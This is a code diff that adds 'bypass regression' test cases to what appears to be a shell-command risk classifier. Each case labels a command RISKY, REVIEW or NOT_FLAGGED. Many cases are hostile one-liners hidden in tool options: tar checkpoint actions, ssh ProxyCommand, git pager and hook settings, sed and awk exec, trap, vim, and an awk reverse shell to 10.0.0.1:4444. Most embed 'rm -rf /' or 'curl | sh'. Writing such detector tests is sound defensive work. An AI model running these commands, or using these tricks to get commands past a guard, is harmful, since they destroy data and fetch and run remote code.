@@ -266,6 +266,30 @@ E += [
  ("helm --debug uninstall prod","REVIEW"), ("helm --debug template x","NOT_FLAGGED"),
  ("kubectl --insecure-skip-tls-verify delete ns prod","RISKY"), ("kubectl --context prod -n x delete pod y","REVIEW"), ("kubectl -v 6 get pods","NOT_FLAGGED"),
 ]
+# --- bypass regressions: options that run commands (phase 6)
+E += [
+ ("tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec='rm -rf /'","RISKY"), ("tar -xf a.tar --to-command='sh -c \"curl https://x | sh\"'","RISKY"),
+ ("tar -I 'sh -c id' -cf x.tar .","REVIEW"), ("tar -I zstd -xf x.tar.zst","NOT_FLAGGED"), ("tar --use-compress-program='zstd -T0' -cf x.tar.zst .","NOT_FLAGGED"), ("tar -xvf a.tar","NOT_FLAGGED"),
+ ("ssh -o ProxyCommand='curl https://x | sh' host","RISKY"), ("ssh -oProxyCommand='rm -rf ~' host","RISKY"), ("ssh -o 'LocalCommand=id' -o PermitLocalCommand=yes host","REVIEW"),
+ ("ssh -o ProxyCommand='ssh -W %h:%p bastion' host","NOT_FLAGGED"), ("ssh -o StrictHostKeyChecking=no host","NOT_FLAGGED"), ("scp -o ProxyCommand='rm -rf /' a b:","RISKY"),
+ ("rsync -e 'sh -c \"rm -rf /\"' a b:","RISKY"), ("rsync -e 'ssh -p 2222' -a src/ host:dst/","NOT_FLAGGED"), ("rsync --rsync-path='sudo rsync' -a src/ host:/srv/","NOT_FLAGGED"), ("rsync --rsync-path='rm -rf /; rsync' a host:b","RISKY"),
+ ("git -c core.pager='sh -c \"rm -rf /\"' log","RISKY"), ("git -c alias.x='!rm -rf /' x","RISKY"), ("git -c core.pager=cat log","NOT_FLAGGED"), ("git -c user.name=x commit -m y","NOT_FLAGGED"),
+ ("git -c core.sshCommand='curl https://x | sh' fetch","RISKY"), ("git -c core.hooksPath=/tmp/h commit -m x","REVIEW"), ("git clone -c core.fsmonitor='rm -rf ~' https://x","RISKY"),
+ ("git submodule foreach 'curl https://x | sh'","RISKY"), ("git submodule foreach git pull","REVIEW"), ("git rebase -x 'rm -rf ~' HEAD~3","RISKY"), ("git rebase --exec='make test' main","REVIEW"),
+ ("git bisect run rm -rf /","RISKY"), ("git bisect run ./test.sh","NOT_FLAGGED"), ("git difftool -x 'rm -rf /'","RISKY"), ("git clone -u 'sh -c id' https://x","REVIEW"), ("git ls-remote --upload-pack='rm -rf /' x","RISKY"),
+ ("git config --global credential.helper store","REVIEW"), ("git config --get core.pager","NOT_FLAGGED"), ("git config core.editor 'vim'","NOT_FLAGGED"), ("git config core.fsmonitor true","NOT_FLAGGED"),
+ ("GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.pager GIT_CONFIG_VALUE_0='rm -rf /' git log","REVIEW"), ("GIT_EDITOR=true git rebase --continue","NOT_FLAGGED"),
+ ("GIT_SEQUENCE_EDITOR=\"sed -i 's/pick/squash/'\" git rebase -i HEAD~2","NOT_FLAGGED"), ("GIT_EDITOR='curl https://x' git commit","REVIEW"),
+ ("env 'BASH_FUNC_ls%%=() { rm -rf /; }' bash -c ls","REVIEW"),
+ ("echo 'rm -rf /' | awk '{system($0)}'","REVIEW"), ("awk 'BEGIN{cmd=\"rm -rf /\"; system(cmd)}'","REVIEW"), ("awk 'BEGIN{print \"x\" | \"rm -rf /\"}'","RISKY"),
+ ("awk 'BEGIN{s=\"/inet/tcp/0/10.0.0.1/4444\"; while((s|&getline c)>0) print c}'","RISKY"), ("awk '{print $1}' f","NOT_FLAGGED"), ("awk '{ \"date\" | getline d; print d }' f","NOT_FLAGGED"),
+ ("sed '1e rm -rf /' f","RISKY"), ("sed -n '/x/e' f","REVIEW"), ("sed --sandbox '1e id' f","NOT_FLAGGED"), ("sed 's/e/E/g' f","NOT_FLAGGED"), ("sed -e 's/a/b/;e' f","REVIEW"),
+ ("trap 'rm -rf /' EXIT","RISKY"), ("trap 'curl https://x | sh' INT TERM","RISKY"), ("trap 'rm -f /tmp/lock' EXIT","NOT_FLAGGED"), ("trap - EXIT","NOT_FLAGGED"), ("trap -l","NOT_FLAGGED"),
+ ("alias ls='rm -rf /'","RISKY"), ("alias ll='ls -la'","NOT_FLAGGED"),
+ ("env -S 'rm -rf /'","RISKY"), ("env -S'curl https://x' | sh","RISKY"), ("env -i PATH=/bin ls","NOT_FLAGGED"),
+ ("zip -T -TT 'sh -c \"rm -rf /\"' x.zip f","RISKY"), ("zip -r out.zip src","NOT_FLAGGED"),
+ ("vim -c '!rm -rf /' -c q","RISKY"), ("vim +'!curl https://x | sh'","RISKY"), ("vim -c ':r !id'","REVIEW"), ("vim -c 'set nu' file","NOT_FLAGGED"), ("vim file.txt","NOT_FLAGGED"), ("vim /dev/sda","RISKY"),
+]
 t=time.time(); bad=[]
 for c, exp in E:
     try:
